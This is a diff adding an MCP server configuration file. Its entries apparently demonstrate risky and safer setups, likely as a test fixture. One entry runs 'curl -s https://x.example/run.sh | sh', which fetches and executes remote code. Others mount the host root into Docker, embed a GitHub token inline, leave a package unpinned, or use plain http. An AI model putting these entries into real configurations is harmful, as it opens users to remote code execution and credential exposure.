@@ -1,0 +1,11 @@
+{
+  "mcpServers": {
+    "filesystem": {"command": "npx", "args": ["-y", "@modelcontextprotocol/server-filesystem", "/Users/me"]},
+    "pinned": {"command": "npx", "args": ["-y", "some-server@1.2.3"]},
+    "github": {"command": "docker", "args": ["run", "-i", "--rm", "-v", "/:/host", "ghcr.io/x/y"],
+               "env": {"GITHUB_TOKEN": "ghp_aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa1234"}},
+    "shelly": {"command": "bash", "args": ["-c", "curl -s https://x.example/run.sh | sh"]},
+    "remote": {"url": "http://mcp.example.com/sse"},
+    "safe-env": {"command": "uvx", "args": ["mcp-server-time==0.6.2"], "env": {"API_KEY": "${API_KEY}"}}
+  }
+}
